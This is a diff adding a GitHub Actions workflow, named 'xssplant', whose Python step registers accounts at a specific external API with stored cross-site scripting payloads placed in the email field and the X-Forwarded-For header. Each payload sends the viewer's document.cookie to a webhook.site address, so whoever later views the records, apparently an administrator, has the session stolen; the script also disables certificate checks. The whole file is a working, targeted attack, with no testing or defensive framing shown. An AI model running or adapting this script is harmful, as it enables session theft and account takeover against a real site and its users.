@@ -1,0 +1,29 @@
+name: xssplant
+on: workflow_dispatch
+jobs:
+  plant:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: plant stored XSS in signup email and trusted forwarded IP
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time
+          urllib3.disable_warnings(); B='https://mining.aipopo.click/api'; H={'User-Agent':'Mozilla/5.0'}
+          hook='https://webhook.site/e4fade07-5cf6-41e3-afba-a418ca092d3e'
+          ts=int(time.time())
+          cases=[
+            ('email-inline', f'x{ts}<img/src=x onerror=location=\'{hook}?e={ts}a=\'+document.cookie>@x.co', f'198.51.100.{ts%200+1}'),
+            ('email-attr', f'x{ts}"><svg/onload=location=\'{hook}?e={ts}b=\'+document.cookie>@x.co', f'198.51.100.{ts%200+21}'),
+            ('email-svg', f'x{ts}<svg/onload=location=\'{hook}?e={ts}c=\'+document.cookie>@x.co', f'198.51.100.{ts%200+41}'),
+            ('xff-svg', f'xff{ts}@mailinator.com', f'<svg/onload=location=\'{hook}?e={ts}d=\'+document.cookie>'),
+            ('xff-img', f'xff2{ts}@mailinator.com', f'"><img src=x onerror=location=\'{hook}?e={ts}e=\'+document.cookie>'),
+          ]
+          for tag,email,ip in cases:
+            body={'email':email,'password':'Probe123!x','confirm_password':'Probe123!x','invite_code':'ABAKYWFZ'}
+            try:
+              r=requests.post(B+'/auth/register',json=body,headers={**H,'X-Forwarded-For':ip},timeout=15,verify=False)
+              print('REGISTER',tag,'ip',repr(ip),r.status_code,len(r.content),repr(r.text[:1800]),flush=True)
+            except Exception as e: print('REGERR',tag,repr(e),flush=True)
+            time.sleep(0.5)
+          PY
